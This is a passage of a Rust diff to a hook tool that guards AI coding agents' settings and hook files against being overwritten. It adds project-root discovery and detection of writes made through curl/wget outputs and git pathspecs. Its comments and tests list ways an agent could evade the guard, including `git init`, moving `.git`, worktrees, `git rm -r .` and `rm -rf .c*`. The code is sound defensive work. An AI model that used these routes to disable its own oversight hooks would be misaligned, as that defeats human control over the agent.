@@ -7,6 +7,7 @@
 
 use std::borrow::Cow;
 use std::fs;
+use std::io::Read as _;
 use std::path::{Component, Path, PathBuf};
 
 use crate::config::Config;
@@ -137,8 +138,49 @@ pub struct ProtectedPaths {
 
 impl ProtectedPaths {
     /// Build the protected set from the resolved engine state.
+    ///
+    /// Covers `repo_root` alone; the engine, which knows the directory the
+    /// hook runs in, uses [`Self::collect_around`].
     pub fn collect(repo_root: Option<&Path>, config: &Config) -> Self {
         Self::collect_with_env(repo_root, config, &SystemEnv)
+    }
+
+    /// The protected set of an agent working in `cwd`: that of `repo_root`
+    /// and of every other project root its files may belong to. `cd` and
+    /// `git init` both change which repository is the nearest one, so that
+    /// one alone would leave the files of the others open.
+    pub(crate) fn collect_around(
+        repo_root: Option<&Path>,
+        cwd: Option<&Path>,
+        config: &Config,
+        env: &dyn EnvLookup,
+    ) -> Self {
+        let mut out = Self::collect_with_env(repo_root, config, env);
+        for root in project_roots(cwd, env) {
+            if repo_root != Some(root.as_path()) {
+                out.merge(Self::collect_with_env(Some(&root), config, env));
+            }
+        }
+        out
+    }
+
+    /// Add the files `other` protects.
+    fn merge(&mut self, other: Self) {
+        for (paths, more) in [
+            (&mut self.configs, other.configs),
+            (&mut self.plugins, other.plugins),
+            (&mut self.claude_settings, other.claude_settings),
+            (&mut self.codex_settings, other.codex_settings),
+            (&mut self.hook_scripts, other.hook_scripts),
+            (&mut self.copilot_settings, other.copilot_settings),
+            (&mut self.kiro_settings, other.kiro_settings),
+            (&mut self.pi_settings, other.pi_settings),
+            (&mut self.opencode_settings, other.opencode_settings),
+            (&mut self.cursor_settings, other.cursor_settings),
+            (&mut self.cline_settings, other.cline_settings),
+        ] {
+            merge_paths(paths, more);
+        }
     }
 
     /// Hermetic variant used by tests; collapses to [`Self::collect`]
@@ -358,30 +400,31 @@ impl ProtectedPaths {
     /// [`Self::classify_input_prepared`] instead.
     pub fn classify_input(&self, input: &HookInput) -> ProtectedKinds {
         let paths = crate::facts::path::extract_all(input);
-        self.classify_input_prepared(input, &paths, &[], None)
-    }
-
-    /// Classify the union of `paths` (tool-input derived) and `extra`
-    /// (engine-supplied, e.g. Bash redirect targets) without forcing
-    /// the caller to allocate a merged `Vec`, reusing an already-parsed
-    /// Bash command (`facts.bash`) so the engine's hot path never
-    /// parses the same command line twice. Pass `None` for `bash` to
-    /// fall back to parsing the payload's `command` string internally.
-    pub(crate) fn classify_input_prepared(
-        &self,
-        input: &HookInput,
-        paths: &[crate::facts::path::FilePath],
-        extra: &[crate::facts::path::FilePath],
-        bash: Option<&crate::facts::shell::Bash>,
-    ) -> ProtectedKinds {
-        let mut out = ProtectedKinds::new();
         let cwd = if self.repo_root.is_none() {
             std::env::current_dir().ok()
         } else {
             None
         };
         let base_dir = self.repo_root.as_deref().or(cwd.as_deref());
-        let candidates = candidate_targets(input, paths.iter().chain(extra.iter()), base_dir, bash);
+        self.classify_input_prepared(input, &paths, None, base_dir)
+    }
+
+    /// Classify `paths` (tool-input derived or engine-supplied, e.g. Bash
+    /// redirect targets) and the Bash command, reusing an already-parsed
+    /// Bash command (`facts.bash`) so the engine's hot path never
+    /// parses the same command line twice. Pass `None` for `bash` to
+    /// fall back to parsing the payload's `command` string internally.
+    /// Relative paths are resolved against `base_dir`, the directory the
+    /// tool runs in.
+    pub(crate) fn classify_input_prepared<'a>(
+        &self,
+        input: &HookInput,
+        paths: impl IntoIterator<Item = &'a crate::facts::path::FilePath>,
+        bash: Option<&crate::facts::shell::Bash>,
+        base_dir: Option<&Path>,
+    ) -> ProtectedKinds {
+        let mut out = ProtectedKinds::new();
+        let candidates = candidate_targets(input, paths, base_dir, bash);
         for cand in &candidates {
             let kind = match cand {
                 Candidate::Exact(p) => self.match_path(p),
@@ -394,6 +437,7 @@ impl ProtectedPaths {
                 Candidate::Basename(name) => self.match_basename(name),
                 Candidate::Suffix(tail) => self.match_suffix(tail),
                 Candidate::Glob(pattern, tree) => self.match_glob(pattern, *tree),
+                Candidate::Pathspec(spec, top) => self.match_pathspec(spec, top),
             };
             if let Some(kind) = kind {
                 out.push_unique(kind);
@@ -463,8 +507,8 @@ impl ProtectedPaths {
         })
     }
 
-    /// Files whose names ptuf cannot read are written into `dir`. The repo
-    /// root and `$HOME` receive such copies all the time (`cp "$f" .`), so
+    /// Files whose names ptuf cannot read are written into `dir`. Project
+    /// roots and `$HOME` receive such copies all the time (`cp "$f" .`), so
     /// only directories dedicated to protected files count.
     fn match_contents(&self, dir: &Path) -> Option<ProtectedKind> {
         let dirs = candidate_spellings(dir);
@@ -478,12 +522,20 @@ impl ProtectedPaths {
         self.match_overwritten(dir, |target, dir| target.parent() == Some(dir))
     }
 
-    /// The repo root and `$HOME`, in each of their spellings.
+    /// The project roots and `$HOME`, in each of their spellings, except for
+    /// roots that [`holds_agent_settings`].
     fn shared_dirs(&self) -> Vec<PathBuf> {
         let home =
             crate::facts::path::resolve_with_env("~", None, &crate::config::scope::SystemEnv);
-        std::iter::once(home.as_path())
+        let roots = self
+            .configs
+            .iter()
+            .filter(|path| path.ends_with(".ptuf.yaml"))
+            .filter_map(|path| path.parent())
             .chain(self.repo_root.as_deref())
+            .filter(|root| !holds_agent_settings(root));
+        std::iter::once(home.as_path())
+            .chain(roots)
             .flat_map(candidate_spellings)
             .collect()
     }
@@ -512,15 +564,56 @@ impl ProtectedPaths {
         pred: impl Fn(&Path, &Path) -> bool,
     ) -> Option<ProtectedKind> {
         let dirs = candidate_spellings(dir);
-        self.tagged_targets()
-            .filter(|(kind, target)| {
-                *kind != ProtectedKind::Binary
-                    && !(*kind == ProtectedKind::HookScript
-                        && target.file_stem().is_some_and(|stem| stem == "ptuf"))
-            })
+        self.targets_without_binary()
             .find(|(_, target)| {
                 let target = fold_case(target, CASE_INSENSITIVE_FS);
                 dirs.iter().any(|dir| pred(&target, dir))
+            })
+            .map(|(kind, _)| kind)
+    }
+
+    fn targets_without_binary(&self) -> impl Iterator<Item = (ProtectedKind, &Path)> {
+        self.tagged_targets().filter(|(kind, target)| {
+            *kind != ProtectedKind::Binary
+                && !(*kind == ProtectedKind::HookScript
+                    && target.file_stem().is_some_and(|stem| stem == "ptuf"))
+        })
+    }
+
+    /// An existing protected file that `spec` singles out (`*/settings.json`).
+    /// A pattern that would match any file with that extension (`*.json`)
+    /// is as broad as `git checkout -- .` and does not count. Case is
+    /// always ignored, as `:(icase)` asks for.
+    fn match_pathspec(&self, spec: &Path, top: &Path) -> Option<ProtectedKind> {
+        let text = |path: &Path| {
+            path.to_string_lossy()
+                .replace(std::path::MAIN_SEPARATOR, "/")
+                .to_lowercase()
+        };
+        // `**/` also matches no directory at all.
+        let specs = spellings(spec).map(|s| text(&s).replace("**/", "*"));
+        let below_specs = specs.each_ref().map(|s| format!("{s}/*"));
+        let matches = |path: &str| {
+            specs
+                .iter()
+                .chain(&below_specs)
+                .any(|spec| fnmatch_from(spec.as_bytes(), path.as_bytes()))
+        };
+        let tops = spellings(top);
+        self.targets_without_binary()
+            .find(|(_, target)| {
+                let Some((top, below)) = tops
+                    .iter()
+                    .find_map(|top| Some((top, target.strip_prefix(top).ok()?)))
+                else {
+                    return false;
+                };
+                let mut other = top.clone();
+                other.extend(below.iter().map(|_| "x"));
+                if let Some(extension) = target.extension() {
+                    other.set_extension(extension);
+                }
+                matches(&text(target)) && !matches(&text(&other)) && target.exists()
             })
             .map(|(kind, _)| kind)
     }
@@ -569,6 +662,102 @@ impl ProtectedPaths {
         let candidates = candidate_spellings(candidate);
         self.find_kind(|target| candidates.iter().any(|c| c == target))
     }
+}
+
+/// Files that register a hook or hold the policy of the project they are in.
+const PROJECT_MARKERS: &[&str] = &[
+    ".ptuf.yaml",
+    ".ptuf.local.yaml",
+    ".claude/settings.json",
+    ".claude/settings.local.json",
+    ".codex/config.toml",
+    ".codex/hooks.json",
+    ".github/hooks/ptuf.json",
+    ".kiro/agents",
+    ".kiro/hooks",
+    ".pi/settings.json",
+    ".pi/extensions",
+    ".opencode/plugin",
+    ".opencode/plugins",
+    ".cursor/hooks.json",
+    ".clinerules/hooks",
+];
+
+/// The directories whose project files are protected from an agent in `cwd`:
+/// `CLAUDE_PROJECT_DIR`, and at or above either of the two
+///
+/// - every repository, not just the nearest: the agent can make a nested one,
+///   or a worktree, for which the main checkout counts too;
+/// - a directory holding a [`PROJECT_MARKERS`] file: its `.git` may have been
+///   moved away. Below a repository, a policy file alone does not count, as
+///   it is an ordinary file there (`fixtures/.ptuf.yaml`).
+fn project_roots(cwd: Option<&Path>, env: &dyn EnvLookup) -> Vec<PathBuf> {
+    let home = env.var_os("HOME").map(PathBuf::from);
+    let project = env
+        .var_os("CLAUDE_PROJECT_DIR")
+        .map(PathBuf::from)
+        .filter(|dir| dir.is_absolute());
+    let mut roots: Vec<PathBuf> = project.iter().cloned().collect();
+    for start in cwd.into_iter().chain(project.as_deref()) {
+        // From the top, so that a repository is seen before what it holds.
+        let mut in_repository = false;
+        for dir in start.ancestors().collect::<Vec<_>>().into_iter().rev() {
+            let has_git = dir.join(".git").exists();
+            in_repository |= has_git;
+            let was_repository = || {
+                home.as_deref() != Some(dir)
+                    && PROJECT_MARKERS
+                        .iter()
+                        .filter(|file| !in_repository || !file.starts_with(".ptuf"))
+                        .any(|file| dir.join(file).exists())
+            };
+            if has_git || was_repository() {
+                roots.push(dir.to_path_buf());
+                roots.extend(main_checkout(dir));
+            }
+        }
+    }
+    roots.sort();
+    roots.dedup();
+    roots
+}
+
+/// More than a `.git` file naming the longest path Linux accepts needs.
+const MAX_GIT_FILE_BYTES: u64 = 8192;
+
+/// The main checkout of the worktree at `dir`, whose `.git` is a file naming
+/// `<main checkout>/.git/worktrees/<name>`.
+fn main_checkout(dir: &Path) -> Option<PathBuf> {
+    let file = dir.join(".git");
+    // Opening a FIFO would hang the hook.
+    if !fs::metadata(&file).ok()?.is_file() {
+        return None;
+    }
+    let mut body = String::new();
+    fs::File::open(file)
+        .and_then(|file| file.take(MAX_GIT_FILE_BYTES).read_to_string(&mut body))
+        .ok()?;
+    let git_dir = dir.join(body.strip_prefix("gitdir:")?.trim());
+    let worktrees = git_dir.parent().filter(|d| d.ends_with(".git/worktrees"))?;
+    Some(crate::facts::path::normalize_components(
+        worktrees.parent()?.parent()?,
+    ))
+}
+
+/// Whether `root` is a directory agents keep their settings in, which
+/// `git init .claude` makes a project root without changing its purpose.
+fn holds_agent_settings(root: &Path) -> bool {
+    PROJECT_MARKERS.iter().any(|file| {
+        Path::new(file)
+            .ancestors()
+            .any(|dir| dir != Path::new("") && root.ends_with(dir))
+    })
+}
+
+fn merge_paths(paths: &mut Vec<PathBuf>, more: Vec<PathBuf>) {
+    paths.extend(more);
+    paths.sort();
+    paths.dedup();
 }
 
 /// Kiro hook registration files in the repo and `$HOME` scopes: every
@@ -820,6 +1009,9 @@ enum Candidate {
     /// component by component. The flag marks a tree writer (`rm -rf
     /// .c*`), which also takes everything under a matching directory.
     Glob(PathBuf, bool),
+    /// A pathspec git itself expands, whose `*` also matches `/` and a
+    /// leading `.`, and the top of the work tree it searches.
+    Pathspec(PathBuf, PathBuf),
 }
 
 /// Writer heads whose positional arguments are write targets.
@@ -1168,7 +1360,6 @@ fn walk_shell(
             }
             for (a, reach) in copy_targets(head, &argv.args)
                 .into_iter()
-                .chain(git_mv_targets(&argv))
                 .chain(option_outputs(&argv))
                 .chain(tar_targets(&argv))
                 .chain(unzip_target(&argv))
@@ -1178,8 +1369,17 @@ fn walk_shell(
             for a in fetcher_outputs(&argv) {
                 push(&a, cwd.as_deref(), lost_cwd, Reach::File, out);
             }
-            for a in git_path_writes(&argv) {
-                push(a, cwd.as_deref(), lost_cwd, Reach::File, out);
+            let writes = git_writes(&argv);
+            if !writes.is_empty() {
+                for base in git_bases(&argv, cwd.as_deref(), lost_cwd, base_dir) {
+                    for write in &writes {
+                        let dir = if write.from_top { &base.top } else { &base.dir };
+                        push(&write.path, dir.as_deref(), base.lost, write.reach, out);
+                        if let (true, Some(dir), Some(top)) = (write.expands, dir, &base.top) {
+                            out.push(Candidate::Pathspec(dir.join(&write.path), top.clone()));
+                        }
+                    }
+                }
             }
         }
         // Redirect targets in this segment, resolved against the
@@ -1654,72 +1854,407 @@ fn unzip_target(argv: &crate::facts::shell::Argv) -> Option<(String, Reach)> {
     Some((dir.to_owned(), Reach::Unpacked))
 }
 
-/// Files a downloader writes: `curl -o` / `--output` (and `-O` /
-/// `--remote-name` as the URL basename, under `--output-dir`), `wget -O`
-/// / `--output-document` (or the URL basename under `-P`), `aria2c -o`
-/// under `-d`.
-fn fetcher_outputs(argv: &crate::facts::shell::Argv) -> Vec<String> {
-    let head = argv.head_basename();
-    if !matches!(head, "curl" | "wget" | "aria2c") {
+/// The options that decide where a downloader saves.
+struct Fetcher {
+    /// Short options that take the rest of the cluster or the next word.
+    short_values: &'static str,
+    output: (&'static str, &'static str),
+    dir: Option<(&'static str, &'static str)>,
+    /// Options that save under the URL's file name.
+    url_name: &'static [&'static str],
+    /// `url_name` still applies to some URL when `output` is given.
+    url_name_with_output: bool,
+    /// Saves under the URL's file name without being asked to.
+    saves_by_default: bool,
+}
+
+fn fetcher(head: &str) -> Option<Fetcher> {
+    Some(match head {
+        "curl" => Fetcher {
+            short_values: "AbcCdDeEFHKmoPQrtTuUwxXyYz",
+            output: ("o", "--output"),
+            dir: Some(("", "--output-dir")),
+            url_name: &["O", "--remote-name", "--remote-name-all"],
+            // Each `-o` / `-O` goes with one URL.
+            url_name_with_output: true,
+            saves_by_default: false,
+        },
+        "wget" => Fetcher {
+            short_values: "aABDeiIlnoOPQRtTUwX",
+            output: ("O", "--output-document"),
+            dir: Some(("P", "--directory-prefix")),
+            url_name: &[],
+            url_name_with_output: false,
+            saves_by_default: true,
+        },
+        "aria2c" => Fetcher {
+            short_values: "adijklmMoOstTuUx",
+            output: ("o", "--out"),
+            dir: Some(("d", "--dir")),
+            // `-Z` ignores `-o`.
+            url_name: &["Z", "--force-sequential"],
+            url_name_with_output: true,
+            saves_by_default: true,
+        },
+        "http" | "https" | "xh" | "xhs" => Fetcher {
+            short_values: "aAops",
+            output: ("o", "--output"),
+            dir: None,
+            url_name: &["d", "--download"],
+            url_name_with_output: false,
+            saves_by_default: false,
+        },
+        "fetch" => Fetcher {
+            short_values: "BcfhiNoSTw",
+            output: ("o", "--output"),
+            dir: None,
+            url_name: &[],
+            url_name_with_output: false,
+            saves_by_default: true,
+        },
+        _ => return None,
+    })
+}
+
+/// Files a downloader writes: the value of its output option, or the file
+/// name of each URL, under its output directory.
+pub(crate) fn fetcher_outputs(argv: &crate::facts::shell::Argv) -> Vec<String> {
+    // `wget2` reads its options like `wget`.
+    let head = argv
+        .head_basename()
+        .trim_end_matches(|c: char| c.is_ascii_digit() || c == '.');
+    let Some(tool) = fetcher(head) else {
         return Vec::new();
-    }
+    };
+    // curl starts over at `--next`, `--output-dir` included.
+    argv.args
+        .split(|a| a == "--next" || a == "-:")
+        .flat_map(|args| transfer_outputs(head, &tool, args))
+        .collect()
+}
+
+fn transfer_outputs(head: &str, tool: &Fetcher, args: &[String]) -> Vec<String> {
+    let is = |name: &str, (short, long): (&str, &str)| name == short || is_abbreviation(name, long);
+    let (options, words) = fetcher_words(args, tool.short_values);
     let mut files = Vec::new();
-    let mut dir: Option<String> = None;
-    let mut remote_name = head == "wget";
-    let mut iter = argv.args.iter();
-    while let Some(arg) = iter.next() {
-        let a = arg.as_str();
-        let (name, inline) = match a.split_once('=') {
-            Some((n, v)) if n.starts_with("--") => (n, Some(v.to_owned())),
-            _ => (a, None),
-        };
-        let mut value = || inline.clone().or_else(|| iter.next().cloned());
-        match (head, name) {
-            ("curl", "-o" | "--output")
-            | ("wget", "-O" | "--output-document")
-            | ("aria2c", "-o" | "--out") => {
-                if let Some(v) = value() {
-                    files.push(v);
-                }
-                remote_name = false;
-            },
-            ("curl", "-O" | "--remote-name") => remote_name = true,
-            ("curl", "--output-dir")
-            | ("wget", "-P" | "--directory-prefix")
-            | ("aria2c", "-d" | "--dir") => {
-                dir = value().filter(|d| !d.is_empty());
-            },
-            // Attached values (`-oFILE`); the bare flags matched above.
-            ("curl", s) if s.starts_with("-o") && !s.starts_with("--") => {
-                files.push(s[2..].to_owned())
-            },
-            ("wget", s) if s.starts_with("-O") => files.push(s[2..].to_owned()),
-            _ => {},
+    let mut dir = None;
+    let mut asks_url_name = false;
+    for (name, value) in options {
+        // `--output` also abbreviates `--output-dir`, so it comes first.
+        if is(name, tool.output) {
+            files.extend(value.map(str::to_owned));
+        } else if tool.dir.is_some_and(|dir| is(name, dir)) {
+            dir = value.filter(|d| !d.is_empty());
+        } else {
+            asks_url_name |= tool.url_name.iter().any(|n| is(name, (n, n)));
         }
     }
-    if remote_name && files.is_empty() {
-        files.extend(
-            argv.positional()
-                .filter_map(|u| u.split_once("://").map(|(_, rest)| rest))
-                .filter_map(|rest| rest.split(['?', '#']).next())
-                .filter_map(|p| p.split_once('/').map(|(_, path)| path))
-                .filter_map(|path| path.rsplit('/').next())
-                .filter(|b| !b.is_empty())
-                .map(str::to_owned),
-        );
+    // wget's `-P` does not move a file named by `-O`.
+    if head == "wget" && !files.is_empty() {
+        dir = None;
+    }
+    let by_url = if files.is_empty() {
+        asks_url_name || tool.saves_by_default
+    } else {
+        asks_url_name && tool.url_name_with_output
+    };
+    if by_url {
+        for url in words {
+            url_file_names(url, head, &mut files);
+        }
     }
     files
         .into_iter()
         .filter(|f| f != "-")
-        .map(|f| join_dir(dir.as_deref(), &f))
+        .map(|f| join_dir(dir, &f))
         .collect()
 }
 
-/// `git mv` moves files the way `mv` does.
-fn git_mv_targets(argv: &crate::facts::shell::Argv) -> Vec<(String, Reach)> {
-    match crate::facts::git::subcommand(argv) {
-        Some((index, "mv")) => copy_targets("mv", &argv.args[index + 1..]),
-        _ => Vec::new(),
+/// A downloader's options, named as in [`read_options`], and the words that
+/// may be URLs. A short option takes its value whatever it looks like
+/// (`curl -A -- -o FILE`). Which long options take one is not known here, so
+/// the word after one is read as its value and again on its own, and `--`
+/// does not end the options: an extra name is harmless, a missed one is not.
+fn fetcher_words<'a>(
+    args: &'a [String],
+    short_values: &str,
+) -> (Vec<(&'a str, Option<&'a str>)>, Vec<&'a str>) {
+    let mut options = Vec::new();
+    let mut plain = Vec::new();
+    let mut words = args.iter().map(String::as_str).peekable();
+    while let Some(word) = words.next() {
+        if word.starts_with("--") {
+            options.push(
+                word.split_once('=')
+                    .map_or_else(|| (word, words.peek().copied()), |(n, v)| (n, Some(v))),
+            );
+        } else if let Some(cluster) = word.strip_prefix('-') {
+            for (i, c) in cluster.char_indices() {
+                let (letter, attached) = cluster[i..].split_at(c.len_utf8());
+                if short_values.contains(c) {
+                    let value = Some(attached).filter(|v| !v.is_empty());
+                    options.push((letter, value.or_else(|| words.next())));
+                    break;
+                }
+                options.push((letter, None));
+            }
+        } else {
+            plain.push(word);
+        }
+    }
+    (options, plain)
+}
+
+/// The names a downloader may save `url` under. The scheme is optional, as
+/// it is for the tools. wget keeps the query. wget and aria2c name a
+/// directory `index.html`.
+fn url_file_names(url: &str, head: &str, out: &mut Vec<String>) {
+    let url = url.split('#').next().unwrap_or(url);
+    let (path, query) = url.split_once('?').unwrap_or((url, ""));
+    let path = path.split_once("://").map_or(path, |(_, rest)| rest);
+    let name = path.split_once('/').map_or("", |(_, path)| {
+        path.rsplit_once('/').map_or(path, |(_, name)| name)
+    });
+    let name = if name.is_empty() && matches!(head, "wget" | "aria2c") {
+        "index.html"
+    } else {
+        name
+    };
+    if name.is_empty() {
+        return;
+    }
+    // curl keeps the escapes.
+    if head != "curl" {
+        out.extend(crate::facts::url::percent_decode(name).filter(|n| n != name));
+    }
+    if head == "wget" && !query.is_empty() {
+        out.push(format!("{name}?{query}"));
+    }
+    out.push(name.to_owned());
+}
+
+/// A directory git may resolve its path arguments against.
+struct GitBase {
+    dir: Option<PathBuf>,
+    /// The top of the work tree, where `:/PATH` starts.
+    top: Option<PathBuf>,
+    /// Set when `dir` is not known here (`git -C $X`).
+    lost: bool,
+}
+
+/// Where `git -C DIR` / `--work-tree DIR` make git resolve its path
+/// arguments, for a shell in `cwd`. They start at the work tree when git
+/// runs outside it. Both directories count if that cannot be told.
+fn git_bases(
+    argv: &crate::facts::shell::Argv,
+    cwd: Option<&Path>,
+    lost: bool,
+    repo_root: Option<&Path>,
+) -> Vec<GitBase> {
+    let enter = |raw: &str, dir: Option<&Path>, lost: bool| {
+        let raw = expand_cwd_references(raw, cwd);
+        let next =
+            crate::facts::path::resolve_with_env(&raw, dir, &crate::config::scope::SystemEnv);
+        let unread = crate::facts::git::is_unexpanded(&raw) || raw.contains(UNREAD);
+        let lost = unread || (lost && !Path::new(&raw).is_absolute() && !raw.starts_with('~'));
+        (Some(next), lost)
+    };
+    // Git is in the physical directory, from which it then drops `..` as text.
+    let settle = |(dir, lost): (Option<PathBuf>, bool)| {
+        let dir = dir.map(|dir| if lost { dir } else { resolve_physical(&dir) });
+        (dir, lost)
+    };
+    let (changes, work_tree) = crate::facts::git::work_dirs(argv);
+    let (dir, lost) = settle(
+        changes
+            .into_iter()
+            .fold((cwd.map(Path::to_path_buf), lost), |(dir, lost), raw| {
+                enter(raw, dir.as_deref(), lost)
+            }),
+    );
+    let Some(work_tree) = work_tree else {
+        let top = dir.as_deref().and_then(|dir| {
+            dir.ancestors()
+                .find(|d| d.join(".git").exists())
+                .or(repo_root)
+                .map(Path::to_path_buf)
+        });
+        return vec![GitBase { dir, top, lost }];
+    };
+    let (top, top_lost) = settle(enter(work_tree, dir.as_deref(), lost));
+    let inside = match (&dir, &top) {
+        (Some(dir), Some(top)) if !lost && !top_lost => Some(dir.starts_with(top)),
+        _ => None,
+    };
+    let mut bases = Vec::new();
+    if inside != Some(false) {
+        bases.push(GitBase {
+            dir,
+            top: top.clone(),
+            lost,
+        });
+    }
+    if inside != Some(true) {
+        bases.push(GitBase {
+            dir: top.clone(),
+            top,
+            lost: top_lost,
+        });
+    }
+    bases
+}
+
+/// A path a git subcommand overwrites or removes.
+struct GitWrite {
+    path: String,
+    reach: Reach,
+    /// Whether `path` starts at the top of the work tree.
+    from_top: bool,
+    /// Whether git matches `path` as a pattern ([`Candidate::Pathspec`]).
+    expands: bool,
+}
+
+/// What a git subcommand overwrites or removes.
+///
+/// A pathspec naming a directory covers everything under it. `git checkout`
+/// / `git restore` of the whole tree (`git checkout -- .`) is everyday work
+/// and stays out through [`Reach::Unpacked`]; `git rm -r .` deletes the
+/// protected files for good, as `rm -rf .` does.
+fn git_writes(argv: &crate::facts::shell::Argv) -> Vec<GitWrite> {
+    let Some((index, sub)) = crate::facts::git::subcommand(argv) else {
+        return Vec::new();
+    };
+    let write = |path: &str, reach, from_top| GitWrite {
+        path: path.to_owned(),
+        reach,
+        from_top,
+        expands: false,
+    };
+    if sub == "mv" {
+        // `git mv` moves files the way `mv` does.
+        return copy_targets("mv", &argv.args[index + 1..])
+            .into_iter()
+            .map(|(path, reach)| write(&path, reach, false))
+            .collect();
+    }
+    let index_only = writes_index_only(sub, &argv.args[index..]);
+    let icase_everywhere = argv.args[..index].iter().any(|a| a == "--icase-pathspecs");
+    let mut out = Vec::new();
+    let mut excludes = false;
+    for word in git_path_writes(argv) {
+        let spec = read_pathspec(word);
+        if spec.exclude {
+            excludes = true;
+            continue;
+        }
+        let (path, from_top) = (spec.path, spec.from_top);
+        let expands =
+            !index_only && (spec.icase || icase_everywhere || path.contains(['*', '?', '[']));
+        out.push(GitWrite {
+            expands,
+            ..write(path, Reach::File, from_top)
+        });
+        if index_only {
+            continue;
+        }
+        out.push(if sub == "rm" {
+            // Only git reads magic, so a `*` after it is not the shell's,
+            // which would leave dot files out.
+            let path = if path == word { path } else { all_of_dir(path) };
+            write(path, Reach::Copied, from_top)
+        } else {
+            write(all_of_dir(path), Reach::Unpacked, from_top)
+        });
+    }
+    // Excluding alone selects the rest: below the cwd for `git rm`, of the
+    // whole work tree for the others in some git versions.
+    if excludes && !index_only {
+        if sub != "rm" {
+            out.push(write(".", Reach::Unpacked, true));
+            out.push(write(".", Reach::Unpacked, false));
+        } else if out.is_empty() {
+            out.push(write(".", Reach::Copied, false));
+        }
+    }
+    out
+}
+
+/// `DIR` for `DIR/*`, which names the same files.
+fn all_of_dir(mut path: &str) -> &str {
+    while let Some(dir) = path.strip_suffix('*') {
+        match dir.trim_end_matches('*') {
+            "" => return ".",
+            dir if dir.ends_with('/') => path = dir.trim_end_matches('/'),
+            _ => break,
+        }
+    }
+    path
+}
+
+/// Whether `git rm --cached` / `git restore --staged` leaves the files on
+/// disk alone. Any option not known to keep it that way (`--no-cached`,
+/// `--worktree`, `-SW`) counts as a write.
+fn writes_index_only(sub: &str, args: &[String]) -> bool {
+    let (index, harmless): (&[&str], &[&str]) = match sub {
+        "rm" => (
+            &["--cached"],
+            &["-r", "-f", "-rf", "-fr", "--force", "-q", "--quiet"],
+        ),
+        "restore" => (&["--staged", "-S"], &["-s", "--source", "-q", "--quiet"]),
+        _ => return false,
+    };
+    let mut options = args
+        .iter()
+        .map(String::as_str)
+        .take_while(|a| *a != "--")
+        .filter(|a| a.starts_with('-'));
+    let mut found = false;
+    options.all(|a| {
+        let is_index = index.contains(&a);
+        found |= is_index;
+        is_index || harmless.contains(&a) || a.starts_with("--source=")
+    }) && found
+}
+
+/// A pathspec without its magic.
+struct Pathspec<'a> {
+    path: &'a str,
+    /// `:/PATH`, `:(top)PATH`
+    from_top: bool,
+    /// `:!PATH`, `:^PATH`, `:(exclude)PATH`
+    exclude: bool,
+    /// `:(icase)PATH`
+    icase: bool,
+}
+
+fn read_pathspec(word: &str) -> Pathspec<'_> {
+    let Some(rest) = word.strip_prefix(':') else {
+        return Pathspec {
+            path: word,
+            from_top: false,
+            exclude: false,
+            icase: false,
+        };
+    };
+    let (path, from_top, exclude, icase) =
+        if let Some((magic, path)) = rest.strip_prefix('(').and_then(|r| r.split_once(')')) {
+            let has = |name| magic.split(',').any(|m| m.trim() == name);
+            (path, has("top"), has("exclude"), has("icase"))
+        } else {
+            let path = rest.trim_start_matches(['/', '!', '^']);
+            let magic = &rest[..rest.len() - path.len()];
+            (
+                path.strip_prefix(':').unwrap_or(path),
+                magic.contains('/'),
+                magic.contains(['!', '^']),
+                false,
+            )
+        };
+    Pathspec {
+        path: if path.is_empty() { "." } else { path },
+        from_top,
+        exclude,
+        icase,
     }
 }
 
@@ -1760,7 +2295,7 @@ fn git_path_writes(argv: &crate::facts::shell::Argv) -> Vec<&str> {
 
 /// Replace references to the current directory (`$PWD`, `${PWD}`,
 /// `$(pwd)`) with the directory the shell is in.
-fn expand_cwd_references(raw: &str, cwd: Option<&Path>) -> String {
+pub(crate) fn expand_cwd_references(raw: &str, cwd: Option<&Path>) -> String {
     let Some(cwd) = cwd.and_then(Path::to_str).filter(|_| raw.contains('$')) else {
         return raw.to_owned();
     };
@@ -2009,6 +2544,166 @@ mod tests {
                 .iter()
                 .any(|q| q == &PathBuf::from("/h/.codex/hooks.json"))
         );
+    }
+
+    /// A tree of `files` below a temporary directory.
+    fn tree(files: &[&str]) -> (tempfile::TempDir, PathBuf) {
+        let tmp = tempfile::TempDir::new().expect("tempdir");
+        let base = canonicalize(tmp.path()).expect("canonical");
+        for file in files {
+            let file = base.join(file);
+            fs::create_dir_all(file.parent().expect("parent")).expect("mkdir");
+            fs::write(file, "").expect("write");
+        }
+        (tmp, base)
+    }
+
+    fn roots(base: &Path, cwd: &str, env: &[(&str, &str)]) -> Vec<String> {
+        project_roots(Some(&base.join(cwd)), &MapEnv::new(env))
+            .iter()
+            .filter_map(|root| root.strip_prefix(base).ok())
+            .map(|root| root.to_string_lossy().into_owned())
+            .collect()
+    }
+
+    #[test]
+    fn project_roots_hold_every_enclosing_repository() {
+        let (_tmp, base) = tree(&[
+            "r/.git/HEAD",
+            "r/sub/.git/HEAD",
+            "r/sub/.ptuf.yaml",
+            "r/scripts/.ptuf.yaml",
+            "out/x",
+        ]);
+        assert_eq!(roots(&base, "r/sub", &[]), ["r", "r/sub"]);
+        // A policy file below a repository does not make a root.
+        assert_eq!(roots(&base, "r/scripts", &[]), ["r"]);
+        assert_eq!(roots(&base, "out", &[]), [""; 0]);
+        let project = base.join("r").display().to_string();
+        let env = [("CLAUDE_PROJECT_DIR", project.as_str())];
+        assert_eq!(roots(&base, "out", &env), ["r"]);
+        assert_eq!(roots(&base, "out", &[("CLAUDE_PROJECT_DIR", "r")]), [""; 0]);
+    }
+
+    #[test]
+    fn project_roots_survive_moving_the_git_directory() {
+        let (_tmp, base) = tree(&["r/.claude/settings.json", "r/scripts/x", "r/sub/.git/HEAD"]);
+        for cwd in ["r", "r/scripts"] {
+            assert_eq!(roots(&base, cwd, &[]), ["r"], "{cwd}");
+        }
+        assert_eq!(roots(&base, "r/sub", &[]), ["r", "r/sub"]);
+        // `git init ..` does not turn it into an ordinary directory.
+        fs::create_dir_all(base.join(".git")).expect("mkdir");
+        assert_eq!(roots(&base, "r/scripts", &[]), ["", "r"]);
+        fs::remove_dir(base.join(".git")).expect("rmdir");
+        // `$HOME` has such files without being a project.
+        let home = base.join("r").display().to_string();
+        assert_eq!(roots(&base, "r/scripts", &[("HOME", &home)]), [""; 0]);
+    }
+
+    #[test]
+    fn project_roots_reach_the_main_checkout_of_a_worktree() {
+        let (_tmp, base) = tree(&["r/.git/HEAD", "wt/x", "mod/x"]);
+        let git_dir = base.join("r/.git/worktrees/wt");
+        fs::write(
+            base.join("wt/.git"),
+            format!("gitdir: {}\n", git_dir.display()),
+        )
+        .expect("write");
+        assert_eq!(roots(&base, "wt", &[]), ["r", "wt"]);
